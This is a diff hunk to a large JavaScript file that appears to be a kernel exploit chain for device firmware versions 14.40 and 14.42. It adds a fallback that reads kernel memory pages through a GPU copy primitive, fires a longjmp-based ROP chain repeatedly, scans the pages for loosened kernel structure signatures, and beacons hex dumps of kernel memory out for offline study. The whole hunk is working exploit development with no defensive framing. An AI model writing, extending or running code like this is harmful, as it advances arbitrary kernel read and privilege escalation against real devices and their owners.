@@ -8745,8 +8745,95 @@ return;
     const p12fdPgSum = p12fdPayPages.length
       ? p12fdPayPages.map((i) => `p${i}=${p12fdAll[i].pays}/${p12fdAll[i].ptrs}/${p12fdAll[i].nz.toString(16)}/${p12fdAll[i].qoff8.toString(16)}`).join(',')
       : `none|pages=${p12fdAll.length}|firstAll=` + p12fdAll.slice(0, 128).map((s, i) => `${i}:${s.pays}/${s.ptrs}/${s.nz.toString(16)}/${s.qoff8.toString(16)}`).join(',');
-    const p12fdEntries = p12fdAll.map((s, i) => ({ s, i })).
+    let p12fdEntries = p12fdAll.map((s, i) => ({ s, i })).
       filter((x) => x.s.pays > 0 && x.s.sampleOff >= 0 && x.s.sampleQ0 > 0n);
+
+    // ── 14.42 fuzzy fallback ─────────────────────────────────────────────
+    // On 14.42 the exact PAY0/PAY1 signature may differ from earlier firmware
+    // (kernel struct layout or initialisation values changed).  When the
+    // precise scan finds nothing, re-scan the most promising pages (those
+    // with kernel pointers) using a relaxed match and dump diagnostics so the
+    // correct 14.42 values can be identified.
+    if (p12fdEntries.length === 0 && (GOT_FW === '14.42' || GOT_FW === '14.40')) {
+      const fuzzyPages = [];
+      // Collect pages that have kernel pointers but no exact payload matches.
+      for (let i = 0; i < p12fdAll.length && fuzzyPages.length < 16; i++) {
+        const s = p12fdAll[i];
+        if (s && s.ptrs > 0 && s.pays === 0) fuzzyPages.push(i);
+      }
+
+      if (fuzzyPages.length > 0) {
+        // Dump the first 64 bytes of up to 4 fuzzy pages for offline analysis.
+        const diagParts = [];
+        for (let d = 0; d < Math.min(fuzzyPages.length, 4); d++) {
+          const pi = fuzzyPages[d];
+          const va = p12fdPageVa(pi);
+          // Read-back via GPU copy into the dst buffer so we see the real
+          // kernel memory, not the stage alias.
+          p12_setup_gpu_copy(va, 0x40); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+          p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+          const bytes = [];
+          for (let b = 0; b < 0x40; b++) {
+            bytes.push(stage_view.getUint8(p12_dst_off + b).toString(16).padStart(2, '0'));
+          }
+          diagParts.push(`p${pi}=` + bytes.join(''));
+        }
+        beacon('P12FD_FUZZY_DIAG', `fw=${GOT_FW}|` + diagParts.join('|'));
+        flush_beacons();
+
+        // Fuzzy scan: relax the PAY0 high-byte and PAY1 high-byte to accept
+        // similar-but-not-identical kernel struct signatures.  This is a
+        // best-effort fallback; the diagnostic dump above provides the ground
+        // truth for a proper fix.
+        const p12fdFuzzyScan = (base) => {
+          let pays = 0, sampleOff = -1, sampleQ0 = 0n;
+          for (let off = 0; off + 0x18 <= 0x1000; off += 8) {
+            const q0lo = stage_view.getUint32(base + off, true);
+            const q0hi = stage_view.getUint32(base + off + 4, true);
+            const q8lo = stage_view.getUint32(base + off + 8, true);
+            const q8hi = stage_view.getUint32(base + off + 12, true);
+            const q10lo = stage_view.getUint32(base + off + 0x10, true);
+            const q10hi = stage_view.getUint32(base + off + 0x14, true);
+            // Relaxed: PAY0 high 16 bits ~0x0200, low 32 bits all-ones;
+            //          PAY1 high 16 bits ~0x0400, any low 48 bits.
+            const pay0HiMatch = (q8hi & 0xFFFF0000) === 0x02000000;
+            const pay0LoMatch = q8lo === 0xffffffff;
+            const pay1HiMatch = (q10hi & 0xFFFF0000) === 0x04000000;
+            if (pay0HiMatch && pay0LoMatch && pay1HiMatch && q0hi >= 0xffff8000 &&
+                !(q0hi === 0xffffffff && q0lo === 0xffffffff)) {
+              pays++;
+              if (sampleOff < 0) {
+                sampleOff = off;
+                sampleQ0 = BigInt(q0lo) | (BigInt(q0hi) << 32n);
+              }
+            }
+          }
+          return { pays, sampleOff, sampleQ0 };
+        };
+
+        // Re-scan fuzzy pages and collect any hits.
+        for (const pi of fuzzyPages) {
+          p12_setup_gpu_copy(p12fdPageVa(pi), 0x1000); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+          p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+          const fs = p12fdFuzzyScan(p12_dst_off);
+          if (fs.pays > 0 && fs.sampleOff >= 0 && fs.sampleQ0 > 0n) {
+            // Patch the scan record so the normal entry-processing path picks it up.
+            p12fdAll[pi].pays = fs.pays;
+            p12fdAll[pi].sampleOff = fs.sampleOff;
+            p12fdAll[pi].sampleQ0 = fs.sampleQ0;
+            p12fdAll[pi].sample = 'fuzzy';
+            p12fdPayPages.push(pi);
+            beacon('P12FD_FUZZY_HIT', `p=${pi}|off=0x${fs.sampleOff.toString(16)}|q0=0x${fs.sampleQ0.toString(16)}|pays=${fs.pays}`);
+          }
+        }
+        flush_beacons();
+
+        // Rebuild the entries list with any fuzzy hits included.
+        p12fdEntries = p12fdAll.map((s, i) => ({ s, i })).
+          filter((x) => x.s.pays > 0 && x.s.sampleOff >= 0 && x.s.sampleQ0 > 0n);
+      }
+    }
+
     if (p12fdEntries.length === 0) {
       verdict(`P12FD_ENTRY_MISS|${p12fdPgSum}`, 'fail');
       return;
